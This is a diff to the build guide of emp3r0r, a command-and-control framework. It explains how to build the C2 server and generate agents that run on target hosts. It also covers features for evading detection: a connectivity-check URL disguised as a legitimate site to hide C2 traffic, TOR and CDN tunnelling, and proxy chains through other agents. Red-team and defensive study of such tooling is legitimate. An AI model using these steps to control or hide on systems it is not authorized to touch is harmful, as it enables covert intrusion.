@@ -1,24 +1,4 @@
-# how to build
-
-<!-- vim-markdown-toc GFM -->
-
-* [CC (Command and Control)](#cc-command-and-control)
-    * [Build CC](#build-cc)
-    * [Direct connection](#direct-connection)
-    * [TOR](#tor)
-    * [CDN](#cdn)
-* [Agent (runs on your targets)](#agent-runs-on-your-targets)
-    * [CC Indicator](#cc-indicator)
-    * [Agent proxy](#agent-proxy)
-    * [Auto proxy](#auto-proxy)
-    * [DoH server](#doh-server)
-    * [Direct connection](#direct-connection-1)
-    * [TOR](#tor-1)
-    * [CDN](#cdn-1)
-
-<!-- vim-markdown-toc -->
-
-## CC (Command and Control)
+# CC (Command and Control)
 
 This program includes a terminal UI, allowing you to navigate through emp3r0r's features and control your targets (agents)
 
@@ -27,33 +7,23 @@ Currently, emp3r0r supports:
 - Direct agent to CC connection using HTTP2
 - Connection through TOR via external TOR proxy
 - Connection through CDN using websocket, no external program needed
+- Connection through upstream proxy server (HTTP, SOCKS, etc.)
 
-### Build CC
+## Build CC
 
-Under `./core`, run `build.py` like this:
-
-```text
-❯ ./build.py --target cc
-Clean everything and start over? [Y/n] y
-CC server address (domain name or ip address): 1.2.3.4
-Additional CC server addresses (separate with space): cc.onion cc.yourccserverdomain.com
-[!] Generating new certs...
->> creating serial
-```
+Under `./core`, run `./emp3r0r`, and follow on-screen instructions.
 
 In "additional CC server addresses" prompt, you can add multiple CC server addresses at once
 
-### Direct connection
+If you intend to make the server certificate valid for multiple domains/IPs (for example, a TOR domain and a normal domain), you can do that by adding multiple C2 addresses when prompted.
 
-`1.2.3.4` should be the actual domain/IP address of your CC server, and it has to be reachable for your agents
+## Direct connection (HTTP2 via TLS)
 
-**If your CC server had more than one names, add them in the prompt, this makes sure the generated cert works for all the names**
+After running `./emp3r0r`, the C2 binary will be built if non-existent, and then emp3r0r interface should be brought up, with several tmux panes pre-opened and titled.
 
-To run your CC server: `./emp3r0r`
+Type `help` to get started.
 
-PS I suggest you have [tmux](https://github.com/jm33-m0/emp3r0r/wiki/Tmux) installed before using the CC program
-
-### TOR
+## TOR
 
 To use TOR, you have to [set up a hidden service](https://community.torproject.org/onion-services/setup/) first
 
@@ -77,7 +47,7 @@ When your hidden service is ready, you can build CC program as mentioned in [Bui
 
 To run your CC server: `./emp3r0r`
 
-### CDN
+## CDN
 
 First you need a CDN that can forward websocket traffic for you. FYI, Cloudflare can do that.
 
@@ -114,14 +84,31 @@ To run CC server with CDN support enabled:
 ./cc -cdn2proxy 9000 # 9000 is the listening port of websocket server
 ```
 
-## Agent (runs on your targets)
+# Agent (runs on your targets)
 
-### CC Indicator
+## Build agents
 
-indicator is important if you use direct connection, emp3r0r agent will keep the CC connection alive if the indicator tells it to,
-when indicator tells agent that CC is not online, agent stops CC connection entirely, it turns to poll mode, only sends packets to the indicator
+### Generate an agent binary for a target
 
-so make your indicator less suspicious, for example, you can put a text file containing `emp3r0r` on github
+**One agent build can only be run on one target**, otherwise they will conflict
+
+In emp3r0r's console, type `gen_agent` to build agent binaries, follow on-screen instructions.
+
+Run the generated agent binary (under `./core/build`) on target host.
+
+### Upgrade agent on a target
+
+When the target is connected, type `upgrade_agent`, the target will reconnect with the new version.
+
+## Configurable options
+
+## CC Indicator
+
+This is a URL that works like Windows's [NCSI](http://www.msftncsi.com/ncsi.txt) connectivity check, it's designed to hide the actual C2 traffic.
+
+You can configure this URL to some legit site such as `https://github.com/jm33-m0/emp3r0r`, or some other sites that are considered legit in your target network.
+
+When this option is enabled, agents will request the pre-configured URL, expecting to find a certain text pattern in server's response, when it's found, agents continue to connect to the actual C2 server, if not found, agents will sleep for a pre-configured time span and repeat the process.
 
 ### Agent proxy
 
@@ -136,26 +123,17 @@ Use UDP broadcasting to communicate and form proxy chain to gain Internet access
 Can be disabled if you don't want the agent to send noisy UDP traffic
  (you can adjust the time interval via `broadcast_interval_min` and `broadcast_interval_max` as well)
 
-### DoH server
+### Reverse proxy
+
+This is not a build-time option, but since I have mentioned auto-proxy, I will explain this as well.
+
+This works like `ssh -R`, one connected agent initiates a connection towards another agent (that cannot send outbound traffic), and use that connection to provide SOCKS5 proxy for target agent so it can reach C2.
+
+## DoH server
 
 Use DNS over HTTPS in agent, to secure our DNS requests, you can opt out if this is not a concern or DoH is unavailable
 
-### Direct connection
-
-Under `./core`, run `build.py` like this:
-
-```text
-❯ ./build.py --target agent
-CC server address (domain name or ip address): 1.2.3.4
-CC status indicator: https://github.com/path/to/your/indicator
-[!] Generating new certs...
->> creating serial
-...
-```
-
-**One agent build can only be run on one target**, otherwise they will conflict
-
-`1.2.3.4` should be the actual domain/IP address of your CC server, and it has to be reachable for your agents
+## Direct connection
 
 To run agent with direct connection to CC server, just `./agent`, if you want more control:
 
@@ -174,7 +152,9 @@ Usage of ./agent:
         Suppress output
 ```
 
-### TOR
+I recommend hardcode these variables when using `gen_agent`.
+
+## TOR
 
 Likewise, build the agent with onion domain name as CC IP
 
@@ -184,10 +164,12 @@ On your target, run `./agent`, it will automatically use TOR proxy (`socks5://12
 
 Or if you want to use a different TOR proxy, type `./agent -proxy 'socks5://addr:port'`
 
-### CDN
+## CDN
 
 Same build proccess, use your domain name as CC IP
 
 ```bash
 ./agent -cdnproxy "wss://example.com/emp3r0r"
 ```
+
+I recommend hardcode the proxy address when using `gen_agent`.
